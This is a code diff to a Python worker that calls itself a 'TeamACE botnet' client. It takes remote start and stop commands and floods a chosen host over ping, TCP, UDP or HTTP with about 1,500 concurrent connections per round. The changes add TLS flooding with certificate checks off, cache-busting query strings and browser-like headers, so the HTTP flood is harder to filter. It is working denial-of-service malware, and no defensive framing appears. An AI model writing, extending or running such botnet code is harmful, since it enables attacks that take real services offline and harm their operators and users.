@@ -1,5 +1,6 @@
-# main.py — TeamACE botnet ワーカー（ping/tcp/udp/http + 連続ラウンド + pin保持 + STOP即停止）
-#   payload: {"start":..,"duration":600,"repeat":10,"gap":0,"mode":"ping","host":..,"ip":..,"port":25565,"bytes":1400,"conns":1536,"timeout":1.2,"pin":32}
+# main.py — TeamACE botnet ワーカー
+#   ping/tcp/udp/http + TLS(443) + path + bust + 連続ラウンド + pin保持 + STOP即停止
+#   payload: {"start":..,"duration":600,"repeat":10,"gap":0,"mode":"http","host":"example.com","ip":"","port":443,"bytes":0,"path":"/search?q=test","bust":1,"conns":1536,"timeout":1.2,"pin":32}
 #   STOP:    {"stop":true}  → 走っている接続タスクを cancel して即 ready に戻る
 
 import asyncio
@@ -7,6 +8,7 @@ import json
 import os
 import queue
 import socket
+import ssl
 import struct
 import sys
 import threading
@@ -54,7 +56,7 @@ def summary(line):
         return
     try:
         with open(p, "a", encoding="utf-8") as f:
-            f.write(line + "\n")
+            f.write(line + chr(10))
     except Exception:
         pass
 
@@ -96,6 +98,8 @@ def default_cfg():
         "pin": int(os.environ.get("PIN") or PIN),
         "repeat": 1,
         "gap": 0.0,
+        "path": os.environ.get("HTTP_PATH", "/"),
+        "bust": 1,
     }
 
 
@@ -109,7 +113,7 @@ def merge_cfg(base, over):
         cfg["host"] = str(over["host"]).strip()
     if "ip" in over:
         cfg["ip"] = str(over.get("ip") or "").strip()
-    for k in ("port", "bytes", "conns", "pin", "repeat"):
+    for k in ("port", "bytes", "conns", "pin", "repeat", "bust"):
         v = over.get(k)
         if v not in (None, ""):
             try:
@@ -123,6 +127,8 @@ def merge_cfg(base, over):
                 cfg[k] = float(v)
             except Exception:
                 pass
+    if over.get("path"):
+        cfg["path"] = str(over["path"]).strip() or "/"
     return cfg
 
 
@@ -162,6 +168,7 @@ def publish_stats(phase, elapsed, stats, cfg=None, final=False, retries=2):
         msg["ip"] = cfg.get("ip")
         msg["port"] = cfg.get("port")
         msg["req_bytes"] = cfg.get("bytes")
+        msg["path"] = cfg.get("path")
         msg["conns"] = cfg.get("conns")
         msg["timeout"] = cfg.get("timeout")
         msg["repeat"] = cfg.get("repeat")
@@ -257,10 +264,22 @@ async def tcp_once(ip, port, payload, stats, tmo):
             pass
 
 
-async def http_once(ip, port, host, path, method, payload, stats, tmo):
+async def http_once(ip, port, host, cfg, payload, stats, tmo):
     stats["sent"] += 1
+    path = str(cfg.get("path") or "/")
+    if cfg.get("bust", 1):
+        sep = "&" if "?" in path else "?"
+        path = "%s%sb=%d" % (path, sep, int(time.time() * 1000) % 1000000007)
+    method = "POST" if payload else "GET"
     try:
-        reader, writer = await asyncio.wait_for(asyncio.open_connection(ip, port), tmo)
+        if int(port) == 443:
+            ctx = ssl.create_default_context()
+            ctx.check_hostname = False
+            ctx.verify_mode = ssl.CERT_NONE
+            reader, writer = await asyncio.wait_for(
+                asyncio.open_connection(ip, port, ssl=ctx, server_hostname=host), tmo)
+        else:
+            reader, writer = await asyncio.wait_for(asyncio.open_connection(ip, port), tmo)
     except Exception as e:
         stats["err"] += 1
         bump(stats, "connect:" + type(e).__name__)
@@ -269,11 +288,12 @@ async def http_once(ip, port, host, path, method, payload, stats, tmo):
     try:
         head = ("%s %s HTTP/1.1" % (method, path)).encode()
         head += CRLF + ("Host: %s" % host).encode() + CRLF
-        head += b"User-Agent: Mozilla/5.0" + CRLF
+        head += b"User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)" + CRLF
         head += b"Accept: */*" + CRLF
+        head += b"Accept-Encoding: gzip, br" + CRLF
         head += b"Connection: close" + CRLF
         if payload:
-            head += b"Content-Type: application/octet-stream" + CRLF
+            head += b"Content-Type: application/x-www-form-urlencoded" + CRLF
             head += ("Content-Length: %d" % len(payload)).encode() + CRLF
         head += CRLF
         writer.write(head + (payload or b""))
@@ -319,7 +339,7 @@ async def one_shot(ip, cfg, blobs, stats, tmo):
     if m == "tcp":
         await tcp_once(ip, cfg["port"], blobs["payload"], stats, tmo)
     elif m == "http":
-        await http_once(ip, cfg["port"], cfg["host"], blobs["path"], blobs["method"], blobs["payload"], stats, tmo)
+        await http_once(ip, cfg["port"], cfg["host"], cfg, blobs["payload"], stats, tmo)
     elif m == "udp":
         await udp_once(ip, cfg["port"], blobs["payload"], stats)
     else:
@@ -332,7 +352,7 @@ def make_blobs(cfg):
     return {
         "ping": build_ping(cfg["host"], cfg["port"]),
         "payload": payload,
-        "path": os.environ.get("HTTP_PATH", "/"),
+        "path": str(cfg.get("path") or "/"),
         "method": "POST" if n > 0 else "GET",
     }
 
@@ -443,8 +463,9 @@ async def strike(start, duration, cfg=None):
         except Exception:
             pass
         await asyncio.sleep(min(0.3, tmo))
-    log("事前probe(3回): %s %s(%s):%d ok=%d err=%d %s" % (
-        cfg["mode"], cfg["host"], ip, cfg["port"], probe["ok"], probe["err"], kinds_str(probe)))
+    log("事前probe(3回): %s %s(%s):%d path=%s ok=%d err=%d %s" % (
+        cfg["mode"], cfg["host"], ip, cfg["port"], cfg.get("path") or "-",
+        probe["ok"], probe["err"], kinds_str(probe)))
 
     log("=== 開始: %s %s:%s / conns=%d / tmo=%.1fs / pin=%d / %ds = %dラウンド×%.0fs gap=%.0fs ===" % (
         cfg["mode"].upper(), cfg["host"], cfg["port"], conns, tmo, pin, total, rounds, per, gap))
@@ -561,15 +582,17 @@ async def listen_loop(end_ts, seen):
             mid = m.get("id")
             if mid not in seen:
                 seen.add(mid)
+                cmd = None
+                start_t = 0.0
+                dur_t = 0.0
                 try:
-                    cmd = json.loads(m.get("message", ""))
-                    if isinstance(cmd, dict) and (cmd.get("stop") or str(cmd.get("cmd", "")).lower() == "stop"):
+                    parsed = json.loads(m.get("message", ""))
+                    if isinstance(parsed, dict) and (parsed.get("stop") or str(parsed.get("cmd", "")).lower() == "stop"):
                         cmd = None
-                    elif isinstance(cmd, dict) and "start" in cmd:
-                        start_t = float(cmd["start"])
-                        dur_t = float(cmd.get("duration", 60))
-                    else:
-                        cmd = None
+                    elif isinstance(parsed, dict) and "start" in parsed:
+                        cmd = parsed
+                        start_t = float(parsed["start"])
+                        dur_t = float(parsed.get("duration", 60))
                 except Exception:
                     cmd = None
                 if cmd is not None:
